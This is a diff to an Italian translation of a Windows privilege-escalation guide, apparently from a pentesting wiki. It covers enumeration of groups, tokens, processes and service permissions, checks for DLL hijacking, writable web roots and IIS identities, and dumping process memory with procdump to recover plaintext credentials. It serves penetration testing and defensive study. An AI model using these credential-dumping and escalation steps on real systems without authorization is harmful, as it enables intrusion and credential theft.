@@ -535,20 +535,20 @@ reg query 'HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control\LSA' /v RunAsPPL
 reg query 'HKLM\System\CurrentControlSet\Control\LSA' /v LsaCfgFlags
 ```
 
-### Credenziali memorizzate nella cache
+### <span class="translation-source-anchor" id="cached-credentials"></span>Credenziali memorizzate nella cache
 
-Le **credenziali di dominio** vengono autenticate dalla **Local Security Authority** (LSA) e utilizzate dai componenti del sistema operativo. Quando i dati di accesso di un utente vengono autenticati da un pacchetto di sicurezza registrato, in genere vengono create le credenziali di dominio dell'utente.\
-[**Ulteriori informazioni sulle credenziali memorizzate nella cache**](../stealing-credentials/credentials-protections.md#cached-credentials).
+Le **credenziali di dominio** vengono autenticate dalla **Local Security Authority** (LSA) e utilizzate dai componenti del sistema operativo. Quando i dati di accesso di un utente vengono autenticati da un pacchetto di sicurezza registrato, in genere vengono stabilite le credenziali di dominio dell'utente.\
+[**Ulteriori informazioni sulle credenziali memorizzate nella cache sono disponibili qui**](../stealing-credentials/credentials-protections.md#cached-credentials).
 
 ```bash
 reg query "HKEY_LOCAL_MACHINE\SOFTWARE\MICROSOFT\WINDOWS NT\CURRENTVERSION\WINLOGON" /v CACHEDLOGONSCOUNT
 ```
 
-## Utenti e gruppi
+## <span class="translation-source-anchor" id="users--groups"></span>Utenti e gruppi
 
-### Enumerare utenti e gruppi
+### <span class="translation-source-anchor" id="enumerate-users--groups"></span>Enumerare utenti e gruppi
 
-Dovresti controllare se uno dei gruppi a cui appartieni dispone di autorizzazioni interessanti.
+Verifica se i gruppi di cui fai parte dispongono di autorizzazioni interessanti
 
 ```bash
 # CMD
@@ -565,18 +565,18 @@ Get-ChildItem C:\Users -Force | select Name
 Get-LocalGroupMember Administrators | ft Name, PrincipalSource
 ```
 
-### Gruppi privilegiati
+### <span class="translation-source-anchor" id="privileged-groups"></span>Gruppi con privilegi
 
-Se **appartieni a un gruppo privilegiato, potresti riuscire a scalare i privilegi**. Scopri di più sui gruppi privilegiati e su come sfruttarli per scalare i privilegi qui:
+Se **appartieni a un gruppo con privilegi, potresti riuscire a elevare i tuoi privilegi**. Scopri qui di seguito quali sono i gruppi con privilegi e come sfruttarli per elevare i tuoi privilegi:
 
 
 {{#ref}}
 ../active-directory-methodology/privileged-groups-and-token-privileges.md
 {{#endref}}
 
-### Manipolazione dei token
+### <span class="translation-source-anchor" id="token-manipulation"></span>Manipolazione dei token
 
-**Scopri di più** su cosa sia un **token** in questa pagina: [**Windows Tokens**](../authentication-credentials-uac-and-efs/index.html#access-tokens).\
+**Scopri di più** su cosa sia un **token** in questa pagina: [**Token di Windows**](../authentication-credentials-uac-and-efs/index.html#access-tokens).\
 Consulta la pagina seguente per **scoprire i token interessanti** e come sfruttarli:
 
 
@@ -584,38 +584,38 @@ Consulta la pagina seguente per **scoprire i token interessanti** e come sfrutta
 privilege-escalation-abusing-tokens.md
 {{#endref}}
 
-### Utenti connessi / Sessioni
+### <span class="translation-source-anchor" id="logged-users--sessions"></span>Utenti connessi / Sessioni
 
 ```bash
 qwinsta
 klist sessions
 ```
 
-### Cartelle home
+### <span class="translation-source-anchor" id="home-folders"></span>Cartelle home
 
 ```bash
 dir C:\Users
 Get-ChildItem C:\Users
 ```
 
-### Criteri delle password
+### <span class="translation-source-anchor" id="password-policy"></span>Criteri delle password
 
 ```bash
 net accounts
 ```
 
-### Ottieni il contenuto degli appunti
+### <span class="translation-source-anchor" id="get-the-content-of-the-clipboard"></span>Ottenere il contenuto degli appunti
 
 ```bash
 powershell -command "Get-Clipboard"
 ```
 
-## Processi in esecuzione
+## <span class="translation-source-anchor" id="running-processes"></span>Processi in esecuzione
 
-### Permessi di file e cartelle
+### <span class="translation-source-anchor" id="file-and-folder-permissions"></span>Autorizzazioni per file e cartelle
 
-Prima di tutto, quando elenchi i processi, **controlla se ci sono password nella riga di comando del processo**.\
-Controlla se puoi **sovrascrivere un binario in esecuzione** o se hai i permessi di scrittura sulla cartella del binario per sfruttare eventuali [**attacchi di DLL Hijacking**](dll-hijacking/index.html):
+Per prima cosa, quando elenchi i processi **controlla se nella riga di comando del processo sono presenti password**.\
+Verifica se puoi **sovrascrivere un file binario in esecuzione** o se disponi di autorizzazioni di scrittura sulla cartella del file binario, per sfruttare eventuali [**attacchi di DLL hijacking**](dll-hijacking/index.html):
 
 ```bash
 Tasklist /SVC #List processes running and services
@@ -628,11 +628,11 @@ Get-WmiObject -Query "Select * from Win32_Process" | where {$_.Name -notlike "sv
 Get-Process | where {$_.ProcessName -notlike "svchost*"} | ft ProcessName, Id
 ```
 
-Verifica sempre la presenza di [**debugger electron/cef/chromium**](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md) in esecuzione: potresti sfruttarli per aumentare i privilegi.
+Controlla sempre se sono in esecuzione [**debugger di Electron/CEF/Chromium** : potresti sfruttarli per elevare i privilegi](../../linux-hardening/software-information/electron-cef-chromium-debugger-abuse.md).
 
-Un listener del debugger può rimanere attivo per poco tempo, quindi la sua assenza in una singola rilevazione passiva delle porte non dimostra che non sia mai stato esposto. Metti in relazione ogni listener rilevato con il relativo PID, il proprietario del processo e la possibilità per l'utente con privilegi inferiori di raggiungerlo; il nome di un'applicazione o un flag di debug, da soli, non dimostrano che sia possibile eseguire codice tra utenti. Mantieni passiva l'enumerazione di routine, senza inviare comandi al debugger.
+Un listener di un debugger potrebbe essere attivo solo per breve tempo, quindi la sua assenza da uno snapshot passivo delle porte non dimostra che non sia mai stato esposto. Correla ogni listener osservato con il relativo PID, il proprietario del processo e la possibilità per un utente con privilegi inferiori di raggiungerlo; il solo nome di un'applicazione o un flag di debug non dimostra l'esecuzione di codice tra utenti diversi. Mantieni passiva l'enumerazione di routine, senza inviare comandi al debugger.
 
-**Verifica dei permessi dei binari dei processi**
+**Verifica delle autorizzazioni dei file binari dei processi**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v "system32"^|find ":"') do (
@@ -643,7 +643,7 @@ for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executabl
 )
 ```
 
-**Controllo delle autorizzazioni delle cartelle dei binari dei processi (**[**DLL Hijacking**](dll-hijacking/index.html)**)**
+**Verifica delle autorizzazioni delle cartelle contenenti i file binari dei processi (**[**DLL hijacking**](dll-hijacking/index.html)**)**
 
 ```bash
 for /f "tokens=2 delims='='" %%x in ('wmic process list full^|find /i "executablepath"^|find /i /v
@@ -653,13 +653,13 @@ todos %username%" && echo.
 )
 ```
 
-### Directory dei dynamic preprocessor di Snort
+### <span class="translation-source-anchor" id="snort-dynamic-preprocessor-directories"></span>Directory dei preprocessori dinamici di Snort
 
-Snort 2 può caricare librerie condivise da una `dynamicpreprocessor directory` dichiarata nella configurazione selezionata con `snort.exe -c <config>`. Per un'attività pianificata o un servizio che esegue Snort con un account diverso, esamina quella configurazione specifica e le ACL della directory dei moduli dichiarata. Se il tuo token può creare file in quella directory, il percorso è un candidato da esaminare per l'esecuzione di codice al successivo caricamento dei moduli da parte dell'attività o del servizio. Verifica i privilegi effettivi dell'account di esecuzione, la configurazione attiva, la compatibilità dei moduli e le eventuali restrizioni di negazione o condivisione; una directory scrivibile, da sola, non dimostra un'escalation. La [documentazione di Snort sui dynamic preprocessor](https://www.snort.org/documents/dpx-readme) descrive il caricamento dei moduli in fase di esecuzione.
+Snort 2 può caricare librerie condivise da una `dynamicpreprocessor directory` dichiarata nella configurazione selezionata con `snort.exe -c <config>`. Per un'attività pianificata o un servizio che esegue Snort con un account diverso, esamina la configurazione esatta e l'ACL della directory dei moduli dichiarata. Se il tuo token consente di creare file in quella directory, il percorso merita di essere esaminato per una possibile esecuzione di codice al successivo caricamento dei moduli da parte dell'attività o del servizio. Verifica i privilegi effettivi dell'account di esecuzione, la configurazione attiva, la compatibilità dei moduli e le eventuali restrizioni di negazione o condivisione; una directory scrivibile, da sola, non dimostra un'escalation. [La documentazione dei preprocessori dinamici di Snort](https://www.snort.org/documents/dpx-readme) descrive il caricamento dei moduli in fase di esecuzione.
 
-### Servizio web privilegiato con una document root scrivibile
+### <span class="translation-source-anchor" id="privileged-web-service-with-a-writable-document-root"></span>Servizio Web con privilegi elevati e radice dei documenti scrivibile
 
-In un'installazione Apache su Windows, confronta il percorso dell'eseguibile del servizio e l'account di esecuzione con la `DocumentRoot` nel suo `httpd.conf` attivo. Per una struttura XAMPP convenzionale, esamina `C:\xampp\apache\conf\httpd.conf` e le ACL della document root configurata, spesso `C:\xampp\htdocs`. Se un utente con privilegi inferiori può creare file in quella directory mentre Apache è in esecuzione come `LocalSystem`, l'esecuzione di codice lato server potrebbe superare il confine dei privilegi dell'host. Verifica che il servizio sia in esecuzione, che venga servito il percorso esatto e che un handler lato server elabori il tipo di file; una root scrivibile dimostra soltanto la possibilità di creare file. Esamina le ACL senza scrivere un file di prova:
+In un'installazione Apache su Windows, confronta il percorso dell'eseguibile del servizio e l'account di esecuzione con `DocumentRoot` nel file `httpd.conf` attivo. In una configurazione XAMPP convenzionale, esamina `C:\xampp\apache\conf\httpd.conf` e l'ACL della radice dei documenti configurata, spesso `C:\xampp\htdocs`. Se un utente con privilegi inferiori può creare file in quella radice mentre Apache è in esecuzione come `LocalSystem`, l'esecuzione di codice lato server può oltrepassare il confine dei privilegi dell'host. Verifica che il servizio sia in esecuzione, che venga servito il percorso esatto e che un gestore lato server elabori quel tipo di file; una radice scrivibile dimostra soltanto che è possibile creare file. Esamina le ACL senza scrivere un file di prova:
 
 ```powershell
 Get-CimInstance Win32_Service -Filter "Name='Apache2.4'" | Select-Object Name, State, StartName, PathName
@@ -667,66 +667,66 @@ Select-String -Path 'C:\xampp\apache\conf\httpd.conf' -Pattern '^\s*DocumentRoot
 icacls 'C:\xampp\htdocs'
 ```
 
-Per un'installazione WAMP convenzionale, il servizio potrebbe puntare a un percorso versionato `C:\wamp64\bin\apache\apache*\bin\httpd.exe` (oppure `C:\wamp\...` per un layout a 32 bit), con la configurazione accanto, in `conf\httpd.conf`, e una root predefinita `C:\wamp64\www` o `C:\wamp\www`. Verifica insieme l'immagine esatta del servizio, l'identità con cui viene eseguito, il `DocumentRoot` effettivo (inclusa l'espansione di `${INSTALL_DIR}` e gli override dei virtual host) e l'ACL della root. Una directory WAMP scrivibile non dimostra che Apache venga eseguito come `SYSTEM` o esegua il file fornito. [Apache documenta come un servizio Windows seleziona la propria configurazione](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service).
+In un'installazione WAMP convenzionale, il servizio potrebbe puntare a un percorso versionato come `C:\wamp64\bin\apache\apache*\bin\httpd.exe` (o `C:\wamp\...` in una configurazione a 32 bit), con la configurazione nella cartella `conf\httpd.conf` e una radice predefinita `C:\wamp64\www` o `C:\wamp\www`. Verifica insieme l'immagine esatta del servizio, l'identità con cui viene eseguito, il `DocumentRoot` effettivo (incluse l'espansione di `${INSTALL_DIR}` e le sovrascritture dei virtual host) e l'ACL della radice. Una directory WAMP scrivibile non dimostra che Apache venga eseguito come `SYSTEM` o esegua il file inviato. [La documentazione di Apache spiega come un servizio Windows seleziona la configurazione](https://httpd.apache.org/docs/2.4/platform/windows.html#winnt-service).
 
-### Root IIS scrivibile e identità di rete dell'application pool
+### <span class="translation-source-anchor" id="writable-iis-root-and-application-pool-network-identity"></span>Radice IIS scrivibile e identità di rete del pool di applicazioni
 
-Per IIS, associa una directory fisica scrivibile a un **sito/applicazione attivo** in `applicationHost.config`, quindi identifica il pool configurato e il relativo handler lato server. Il codice inserito in una directory servita viene eseguito con l'identità del pool solo se IIS elabora quel tipo di file e la route è raggiungibile. Verifica l'effettivo accesso dell'utente corrente alla creazione di file, lo stato runtime del sito, l'handler e gli override per percorso prima di considerare una directory scrivibile come esecuzione di codice.
+Per IIS, associa una directory fisica scrivibile a un **sito o un'applicazione attivi** in `applicationHost.config`, quindi identifica il pool configurato e il gestore lato server. Il codice inserito in una directory servita viene eseguito come il pool solo se IIS elabora quel tipo di file e il percorso è raggiungibile. Prima di considerare una directory scrivibile come un caso di esecuzione di codice, verifica l'accesso effettivo dell'utente corrente alla creazione di file, lo stato di esecuzione del sito, il gestore e le eventuali impostazioni specifiche del percorso.
 
-La compilazione dinamica ASP.NET introduce un ulteriore percorso da esaminare: i file generati nella directory di compilazione dell'applicazione. Per impostazione predefinita, si tratta di una directory `Temporary ASP.NET Files` sotto l'installazione .NET Framework pertinente, ma `<compilation tempDirectory>` dell'applicazione può modificarla. [Microsoft documenta il percorso e le sottodirectory specifiche per applicazione](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) e [raccomanda di isolare le directory di compilazione quando gli application pool non si considerano attendibili a vicenda](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories). Se un token con privilegi inferiori può modificare il codice sorgente generato nella cache della **specifica** applicazione, determina se l'applicazione lo ricompila con un'[identità del processo worker](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) più privilegiata. Una ACL di file o directory, da sola, non dimostra l'esecuzione di codice: correla la cache con l'applicazione attiva, il token effettivo e la relativa ACL, le impostazioni di compilazione, l'identità del processo e il momento dell'eventuale ricompilazione. Esamina i metadati in sola lettura; durante l'enumerazione non avviare la compilazione né modificare i file della cache.
+La compilazione dinamica ASP.NET introduce un percorso separato da esaminare: i file generati nella directory di compilazione dell'applicazione. Per impostazione predefinita, si tratta di una directory `Temporary ASP.NET Files` all'interno dell'installazione di .NET Framework pertinente, ma `<compilation tempDirectory>` dell'applicazione può cambiarla. [Microsoft documenta la posizione e le sottodirectory specifiche delle applicazioni](https://learn.microsoft.com/en-us/previous-versions/aspnet/ms366723%28v%3Dvs.100%29) e [consiglia di isolare le directory di compilazione quando i pool di applicazioni non si considerano attendibili](https://learn.microsoft.com/en-us/iis/manage/creating-websites/provisioning-iis-7-sites-for-shared-hosting#configuring-aspnet-temporary-compilation-directories). Se un token con privilegi inferiori può modificare il codice sorgente generato nella cache dell'applicazione **specifica** , determina se l'applicazione lo ricompila con un'[identità del processo di lavoro](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities) dotata di privilegi superiori. Un ACL di file o directory, da solo, non dimostra l'esecuzione di codice: correla la cache con l'applicazione attiva, il token effettivo e l'ACL, le impostazioni di compilazione, l'identità del processo e i tempi di un'eventuale ricompilazione. Esamina i metadati in sola lettura; non avviare la compilazione né modificare i file della cache durante l'enumerazione.
 
-Un pool IIS configurato come `ApplicationPoolIdentity` o `NetworkService` si autentica comunemente alle risorse di dominio con l'**account computer host**, anche se il suo token locale può avere privilegi limitati. `LocalSystem` ha già privilegi elevati in locale e usa anch'esso l'account computer in rete; `LocalService` presenta normalmente credenziali di rete anonime. Un pool `SpecificUser` usa invece l'account configurato. [Microsoft documenta questi tipi di identità](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) e [l'identità di rete dell'application pool](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities). Un'impostazione dell'identità omessa può ereditare i valori predefiniti del pool, che variano tra le diverse generazioni di IIS; risolvi quindi la configurazione effettiva invece di dedurla dal nome del pool. Se l'esecuzione di codice raggiunge un pool con identità di rete dell'account computer, valuta i diritti di directory di **quel computer specifico**. [DCSync](../active-directory-methodology/dcsync.md) richiede diritti di replica sul contesto dei nomi del dominio; un ticket dell'account computer o il ruolo dell'host, da soli, non li dimostrano. L'enumerazione passiva dovrebbe esaminare configurazione e ACL senza caricare file, effettuare autenticazioni di rete o richiedere ticket.
+Un pool IIS configurato come `ApplicationPoolIdentity` o `NetworkService` si autentica comunemente alle risorse di dominio come **account del computer host**, anche se il suo token locale può avere privilegi limitati. `LocalSystem` dispone già di privilegi elevati localmente e usa anche l'account del computer in rete; `LocalService` presenta normalmente credenziali di rete anonime. Un pool `SpecificUser` usa invece l'account configurato. [Microsoft documenta questi tipi di identità](https://learn.microsoft.com/en-us/iis/configuration/system.applicationhost/applicationpools/add/processmodel) e [l'identità di rete del pool di applicazioni](https://learn.microsoft.com/en-us/iis/manage/configuring-security/application-pool-identities). Un'impostazione di identità omessa può ereditare i valori predefiniti del pool, che variano tra le generazioni di IIS: determina quindi la configurazione effettiva invece di basarti sul nome del pool. Se l'esecuzione del codice raggiunge un pool con identità di rete dell'account computer, valuta i diritti di directory di quello **specifico computer** . [DCSync](../active-directory-methodology/dcsync.md) richiede diritti di replica sul contesto dei nomi del dominio; un ticket dell'account computer o il ruolo dell'host, da soli, non li dimostrano. L'enumerazione passiva dovrebbe esaminare configurazione e ACL senza caricare file, effettuare autenticazioni di rete o richiedere ticket.
 
-Per un handler ASP.NET leggibile che avvia un processo helper, traccia ogni valore derivato dalla richiesta attraverso autenticazione, decrittazione, convalida e costruzione del comando. Un handler che concatena un token decodificato in `ProcessStartInfo("cmd", "/c ...")` potrebbe consentire ai metacaratteri della shell di modificare il comando; [Microsoft documenta i caratteri speciali di `cmd`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd). Accerta che un chiamante non attendibile possa effettivamente influenzare il valore decodificato e raggiungere l'handler, quindi determina l'identità effettiva dell'application pool o dell'utente impersonato e l'identità del processo figlio. Una riga di codice sorgente leggibile, un listener localhost o una debolezza nel formato del token, da soli, non dimostrano l'esecuzione di comandi privilegiati. Esamina il codice sorgente e la configurazione del pool senza inviare richieste contraffatte né eseguire l'helper durante l'enumerazione passiva.
+Per un gestore ASP.NET leggibile che avvia un processo ausiliario, segui qualsiasi valore derivato dalla richiesta attraverso autenticazione, decrittazione, convalida e costruzione del comando. Un gestore che concatena un token decodificato in `ProcessStartInfo("cmd", "/c ...")` può consentire ai metacaratteri della shell di modificare il comando; [Microsoft documenta i caratteri speciali di `cmd`](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cmd). Verifica che un chiamante non attendibile possa effettivamente influenzare il valore decodificato e raggiungere il gestore, quindi determina l'identità effettiva del pool di applicazioni o quella ottenuta tramite impersonificazione, nonché l'identità del processo figlio. Una riga di codice sorgente leggibile, un listener localhost o una debolezza nel formato del token, da soli, non dimostrano l'esecuzione di comandi con privilegi elevati. Esamina il codice sorgente e la configurazione del pool senza inviare richieste contraffatte né eseguire il processo ausiliario durante l'enumerazione passiva.
 
-Per un servizio PHP su Windows, un percorso controllato dalla richiesta passato a [`include` o `require`](https://www.php.net/manual/en/function.include.php) può valutare un file PHP scrivibile da un utente meno privilegiato con l'identità del worker. Verifica che la richiesta possa raggiungere quell'istruzione, che il percorso risolto indichi un file modificabile dall'utente meno privilegiato e leggibile dal worker, che le restrizioni PHP sul percorso consentano l'include e che il worker venga effettivamente eseguito con privilegi più elevati. Un listener loopback o un file scrivibile, da soli, non dimostrano questa catena; esamina il codice sorgente, l'identità del servizio e le ACL dei file senza invocare l'endpoint durante l'enumerazione passiva.
+Per un servizio PHP su Windows, un percorso controllato dalla richiesta e passato a [`include` o `require`](https://www.php.net/manual/en/function.include.php) può eseguire un file PHP modificabile da un utente con privilegi inferiori usando l'identità del processo di lavoro. Conferma che la richiesta possa raggiungere quell'istruzione, che il percorso risolto identifichi un file modificabile dall'utente con privilegi inferiori e leggibile dal processo di lavoro, che le restrizioni PHP applicabili consentano l'inclusione e che il processo di lavoro venga effettivamente eseguito con privilegi superiori. Un listener loopback o un file modificabile, da soli, non dimostrano questa catena; esamina il codice sorgente, l'identità del servizio e gli ACL dei file senza invocare l'endpoint durante l'enumerazione passiva.
 
-### Estrazione di password dalla memoria
+### <span class="translation-source-anchor" id="memory-password-mining"></span>Ricerca di password in memoria
 
-Puoi creare un dump della memoria di un processo in esecuzione usando **procdump** di sysinternals. Servizi come FTP hanno le **credenziali in chiaro in memoria**: prova a scaricare la memoria e leggere le credenziali.
+Puoi creare un dump della memoria di un processo in esecuzione con **procdump** di Sysinternals. Servizi come FTP conservano le **credenziali in chiaro in memoria**; prova a scaricare la memoria e a leggere le credenziali.
 
 ```bash
 procdump.exe -accepteula -ma <proc_name_tasklist>
 ```
 
-### App GUI non sicure
+### <span class="translation-source-anchor" id="insecure-gui-apps"></span>Applicazioni GUI non sicure
 
-**Le applicazioni eseguite come SYSTEM potrebbero consentire a un utente di avviare una CMD o esplorare directory.**
+**Le applicazioni eseguite come SYSTEM potrebbero consentire a un utente di avviare CMD o esplorare le directory.**
 
-Esempio: "Guida e supporto tecnico di Windows" (Windows + F1), cerca "prompt dei comandi", fai clic su "Fai clic per aprire il prompt dei comandi"
+Esempio: "Guida e supporto tecnico di Windows" (Windows + F1), cercare "prompt dei comandi", fare clic su "Fare clic per aprire il Prompt dei comandi"
 
-### Importazione di file di progetto con privilegi elevati
+### <span class="translation-source-anchor" id="privileged-project-file-import"></span>Importazione di file di progetto con privilegi elevati
 
-Un'applicazione che apre automaticamente progetti da una directory di destinazione scrivibile da un utente con privilegi inferiori attraversa un confine di attendibilità dell'input con l'account dell'importatore. Esamina il **percorso esatto scrivibile**, il processo o l'attività che lo apre, la sua identità effettiva e la build del parser. Un [problema storico di apertura/ripristino di progetti Ghidra](https://github.com/NationalSecurityAgency/ghidra/issues/71) consentiva l'uso di entità esterne XML nei metadati del progetto; un'entità di rete su Windows poteva causare un'autenticazione con l'account dell'importatore, se le [policy di SMB in uscita e NTLM](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-ntlm-blocking) lo consentivano. È un'indicazione di possibile esposizione delle credenziali, non un accesso immediato come amministratore: la risposta deve poter essere usata tramite un percorso separato e autorizzato o vulnerabile, e le build attuali devono essere valutate in base al loro effettivo stato delle patch. Non aprire un progetto appositamente creato durante l'enumerazione passiva; esamina il flusso di importazione e le ACL.
+Un'applicazione che apre automaticamente progetti da una directory di rilascio scrivibile da un utente con privilegi inferiori oltrepassa un confine di attendibilità dell'input con l'account dell'importatore. Esaminare il **percorso esatto scrivibile**, il processo o l'attività che lo apre, l'identità effettiva e la versione del parser. Un [problema storico di apertura/ripristino dei progetti di Ghidra](https://github.com/NationalSecurityAgency/ghidra/issues/71) consentiva l'uso di entità esterne XML nei metadati del progetto; un'entità di rete su Windows potrebbe causare un'autenticazione dall'account dell'importatore se le [norme per SMB in uscita e NTLM](https://learn.microsoft.com/en-us/windows-server/storage/file-server/smb-ntlm-blocking) lo consentono. Si tratta di un possibile vettore di esposizione delle credenziali, non di un accesso amministratore immediato: la risposta deve poter essere sfruttata tramite un percorso separato autorizzato o vulnerabile e le versioni correnti devono essere valutate in base al loro effettivo stato delle patch. Non aprire un progetto appositamente creato durante l'enumerazione passiva; esaminare il flusso di importazione e gli ACL.
 
-## Servizi
+## <span class="translation-source-anchor" id="services"></span>Servizi
 
-Il diritto [`SC_MANAGER_CREATE_SERVICE`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) sull'oggetto Service Control Manager (SCM) è distinto dai diritti su un servizio esistente. Una richiesta di accesso in sola lettura [`OpenSCManager`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) riuscita per quel diritto è un'indicazione da approfondire, non la prova che un nuovo servizio possa essere eseguito. [`CreateService` restituisce un handle](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew) con i diritti di accesso al servizio richiesti al momento della creazione; una successiva riapertura del servizio esegue un controllo di accesso separato e potrebbe non riuscire, anche se fosse possibile usare l'handle originale. Verifica separatamente il token locale o remoto effettivo, i diritti concessi all'handle, l'account del servizio, la policy di avvio e il percorso dell'eseguibile. Non creare né avviare un servizio durante l'enumerazione passiva.
+Il diritto [`SC_MANAGER_CREATE_SERVICE` sull'oggetto Service Control Manager (SCM)](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights) è distinto dai diritti su un servizio esistente. Una richiesta di accesso in sola lettura [`OpenSCManager` andata a buon fine](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-openscmanagerw) per tale diritto è un'indicazione da approfondire, non la prova che si possa eseguire un nuovo servizio. [`CreateService` restituisce un handle](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-createservicew) con i diritti di accesso al servizio richiesti al momento della creazione; la successiva riapertura del servizio comporta un controllo di accesso separato e può non riuscire anche quando sarebbe stato possibile usare l'handle originale. Verificare separatamente il token locale o remoto effettivo, i diritti concessi all'handle, l'account del servizio, i criteri di avvio e il percorso dell'eseguibile. Non creare né avviare un servizio durante l'enumerazione passiva.
 
-Per un percorso di installazione di un servizio remoto, correla quei diritti SCM con una condivisione sul target su cui può scrivere lo **stesso accesso di rete**, la relativa ACL NTFS e un percorso di eseguibile locale che l'account del servizio possa eseguire. Un account non amministrativo può oltrepassare questo confine se sono presenti diritti SCM insolitamente ampi e un percorso di collocazione dei file utilizzabile; una condivisione amministrativa non è un requisito intrinseco. Il solo accesso in scrittura alla condivisione, o la sola indicazione di poter creare un servizio tramite SCM, non dimostra che il nuovo servizio possa essere avviato con un'identità superiore.
+Per un percorso di installazione di un servizio remoto, correlare tali diritti SCM con una condivisione sul sistema di destinazione su cui lo **stesso accesso di rete** può scrivere, con l'ACL NTFS sottostante e con un percorso eseguibile locale utilizzabile dall'account del servizio. Un account non amministrativo può oltrepassare questo confine se sono presenti diritti SCM insolitamente ampi e il percorso di collocamento dei file; una condivisione amministrativa non è un prerequisito intrinseco. Il solo accesso in scrittura alla condivisione o la sola indicazione di poter creare un servizio tramite SCM non dimostrano che il nuovo servizio possa essere avviato con un'identità più privilegiata.
 
-Un servizio esistente potrebbe richiamare un eseguibile di supporto all'avvio, all'arresto o in un altro evento del ciclo di vita, anche se tale eseguibile non è presente nel suo `ImagePath`. Se il nome dell'eseguibile di supporto viene risolto in una directory scrivibile da un utente con privilegi inferiori e il servizio è eseguito con un'identità superiore, l'assenza del file può indicare una possibile sostituzione, a determinate condizioni. Conferma il **codice effettivo del servizio o l'invocazione documentata dell'eseguibile di supporto**, il percorso dell'eseguibile risolto e l'ordine di ricerca, i diritti di creazione della directory, l'identità del servizio e la disponibilità di un trigger del ciclo di vita. Una directory del servizio scrivibile o un file mancante, da soli, non dimostrano che il servizio caricherà il file; durante l'analisi passiva, non avviare né arrestare il servizio.
+Un servizio esistente può richiamare un eseguibile di supporto all'avvio, all'arresto o durante un altro evento del ciclo di vita, anche quando tale eseguibile non è presente nel suo `ImagePath`. Se il nome dell'eseguibile di supporto viene risolto in una directory scrivibile da un utente con privilegi inferiori e il servizio viene eseguito con un'identità più privilegiata, un file di supporto mancante può essere sostituito, a determinate condizioni. Confermare il **codice effettivo del servizio o l'invocazione documentata dell'eseguibile di supporto**, il percorso dell'eseguibile risolto e l'ordine di ricerca, i diritti di creazione nella directory, l'identità del servizio e la disponibilità di un evento che ne attivi il ciclo di vita. Una directory del servizio scrivibile o un file mancante, da soli, non dimostrano che il servizio carichi quel file; durante una verifica passiva non si deve avviare né arrestare il servizio.
 
-Per un servizio esistente, [`SERVICE_START` consente di fornire argomenti a `StartService`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); è distinto da [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights). Esamina il codice del servizio o l'interfaccia documentata prima di considerare il diritto di avvio come qualcosa di più di un diritto di controllo. Se usa un argomento selezionato dal chiamante come percorso di log o esportazione, verifica l'identità del servizio, il flusso esatto dall'argomento alla scrittura, le restrizioni sul percorso e le autorizzazioni del **file creato**. Una scrittura in una directory protetta può portare a un'escalation solo se esiste un consumer o loader con privilegi separati che accetta quel file; un log scrivibile o il solo diritto di avvio non sono sufficienti. L'inventario passivo non dovrebbe avviare il servizio né creare un file di prova.
+Per un servizio esistente, [`SERVICE_START` consente di fornire argomenti a `StartService`](https://learn.microsoft.com/en-us/windows/win32/api/winsvc/nf-winsvc-startservicew); è distinto da [`SERVICE_CHANGE_CONFIG`](https://learn.microsoft.com/en-us/windows/win32/services/service-security-and-access-rights). Esaminare il codice o l'interfaccia documentata del servizio prima di considerare il diritto di avvio qualcosa di più di un diritto di controllo. Se usa un argomento scelto dal chiamante come percorso di log o esportazione, verificare l'identità del servizio, il flusso esatto dall'argomento alla scrittura, le restrizioni sui percorsi e le autorizzazioni del **file creato**. Una scrittura in una directory protetta può diventare un'escalation solo in presenza di un consumer o loader privilegiato separato che accetti quel file; un log scrivibile o il solo diritto di avvio non sono sufficienti. L'inventario passivo non dovrebbe avviare il servizio né creare un file di prova.
 
-Per un agente di monitoraggio NSClient++, un file `nsclient.ini` leggibile è un'**indicazione per la revisione della configurazione**: potrebbe contenere credenziali web, mentre `boot.ini` può reindirizzare la configurazione a un'altra posizione. Controlla l'account effettivo del servizio, il listener WEB e la policy di accesso, e verifica se il ruolo autenticato può modificare impostazioni o script. L'esecuzione con privilegi richiede inoltre `CheckExternalScripts` (o un altro percorso di esecuzione abilitato), un diritto effettivo per registrare o modificare un comando e un trigger che lo esegua con l'identità del servizio. Un listener limitato al loopback può comunque essere raggiungibile da un utente locale, ma il solo percorso del file, la password o il listener non dimostrano la presenza di tali diritti. Durante l'enumerazione passiva, esamina metadati e autorizzazioni senza mostrare segreti né invocare l'API web. Consulta la [struttura dei file di NSClient++](https://nsclient.org/docs/concepts/file-layout/), le [indicazioni sulla sicurezza di web e script](https://nsclient.org/docs/setup/securing/) e la [configurazione degli script esterni](https://nsclient.org/docs/reference/check/CheckExternalScripts/).
